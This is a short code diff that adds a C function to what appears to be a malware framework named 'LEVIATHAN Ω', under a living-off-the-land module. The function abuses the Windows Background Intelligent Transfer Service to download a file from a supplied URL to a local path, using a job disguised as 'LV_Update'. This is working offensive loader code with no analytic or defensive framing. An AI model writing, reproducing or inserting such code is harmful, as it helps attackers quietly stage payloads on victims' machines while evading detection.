@@ -1,1 +1,2 @@
-// LEVIATHAN Ω — lotl/bits_download.c
+#include "../include/leviathan.h"
+void lotl_bits_download(const char*u,const char*lp){CoInitializeEx(0,0);IBackgroundCopyManager*m=0;CoCreateInstance(&CLSID_BackgroundCopyManager,0,CLSCTX_LOCAL_SERVER,&IID_IBackgroundCopyManager,(void**)&m);if(m){IBackgroundCopyJob*j=0;GUID id;wchar_t wu[512],wp[512];MultiByteToWideChar(CP_ACP,0,u,-1,wu,512);MultiByteToWideChar(CP_ACP,0,lp,-1,wp,512);m->lpVtbl->CreateJob(m,L"LV_Update",BG_JOB_TYPE_DOWNLOAD,&id,&j);if(j){j->lpVtbl->AddFile(j,wu,wp);j->lpVtbl->Resume(j);j->lpVtbl->Release(j);}m->lpVtbl->Release(m);}CoUninitialize();}
